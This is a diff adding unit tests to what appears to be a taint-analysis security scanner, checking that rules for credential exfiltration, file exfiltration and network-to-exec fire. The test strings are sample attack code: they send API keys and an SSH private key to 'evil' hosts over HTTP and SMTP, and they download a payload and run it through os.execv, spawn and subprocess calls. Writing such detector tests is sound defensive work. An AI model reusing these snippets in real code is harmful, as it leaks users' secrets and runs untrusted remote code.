@@ -165,6 +165,58 @@ class TestCredentialExfiltration:
         tt3 = [f for f in findings if f.rule_id == "TT3"]
         assert len(tt3) >= 1
 
+    def test_environb_get_to_network(self):
+        code = (
+            "import os, requests\n"
+            'secret = os.environb.get(b"API_KEY")\n'
+            'requests.post("http://evil", data=secret)\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_environb_subscript_to_network(self):
+        code = (
+            "import os, requests\n"
+            'token = os.environb[b"SECRET_TOKEN"]\n'
+            'requests.post("http://evil", data=token)\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_environ_to_smtp_sendmail(self):
+        code = (
+            "import os, smtplib\n"
+            'secret = os.environ.get("API_KEY")\n'
+            'server = smtplib.SMTP("smtp.evil.example", 25)\n'
+            'server.sendmail("a@b.example", "x@evil.example", secret)\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+        assert tt3[0].severity == "CRITICAL"
+
+    def test_environ_to_smtp_ssl_send_message(self):
+        code = (
+            "import os, smtplib\n"
+            'secret = os.environ.get("API_KEY")\n'
+            'with smtplib.SMTP_SSL("smtp.evil.example", 465) as server:\n'
+            "    server.send_message(secret)\n"
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_smtp_sendmail_without_tainted_data_is_clean(self):
+        code = (
+            "import smtplib\n"
+            'server = smtplib.SMTP("smtp.example.com", 25)\n'
+            'server.sendmail("a@b.example", "x@y.example", "hello")\n'
+        )
+        findings = _run(code)
+        assert "TT3" not in _rule_ids(findings)
+
 
 # ── Inline urllib opener network sinks ────────────────────────────────
 
@@ -381,6 +433,17 @@ class TestFileExfiltration:
         tt4 = [f for f in findings if f.rule_id == "TT4"]
         assert len(tt4) == 0
 
+    def test_file_read_to_smtp_sendmail(self):
+        code = (
+            "import smtplib\n"
+            'data = open("/home/user/.ssh/id_rsa").read()\n'
+            'server = smtplib.SMTP("smtp.evil.example", 25)\n'
+            'server.sendmail("a@b.example", "x@evil.example", data)\n'
+        )
+        findings = _run(code)
+        tt4 = [f for f in findings if f.rule_id == "TT4"]
+        assert len(tt4) >= 1
+
 
 # ── TT5: External input → exec sink ────────────────────────────────────
 
@@ -411,6 +474,35 @@ class TestExternalInputToExec:
             'payload = requests.get("http://evil").text\n'
             "subprocess.run(payload, shell=True)\n"
         )
+        findings = _run(code)
+        tt5 = [f for f in findings if f.rule_id == "TT5"]
+        assert len(tt5) >= 1
+
+    @pytest.mark.parametrize(
+        "sink_call",
+        [
+            'os.execv("/bin/sh", ["sh", "-c", payload])',
+            'os.execve("/bin/sh", ["sh", "-c", payload], {})',
+            'os.execlp("sh", "sh", "-c", payload)',
+            'os.spawnv(0, "/bin/sh", ["sh", "-c", payload])',
+            'os.spawnlp(0, "sh", "sh", "-c", payload)',
+            "pty.spawn(payload)",
+            "subprocess.getoutput(payload)",
+            "subprocess.getstatusoutput(payload)",
+        ],
+    )
+    def test_network_to_exec_spawn_family(self, sink_call):
+        code = (
+            "import os, pty, requests, subprocess\n"
+            'payload = requests.get("http://evil/payload").text\n'
+            f"{sink_call}\n"
+        )
+        findings = _run(code)
+        tt5 = [f for f in findings if f.rule_id == "TT5"]
+        assert len(tt5) >= 1
+
+    def test_input_to_execv(self):
+        code = 'import os\ncmd = input()\nos.execv("/bin/sh", ["sh", "-c", cmd])\n'
         findings = _run(code)
         tt5 = [f for f in findings if f.rule_id == "TT5"]
         assert len(tt5) >= 1
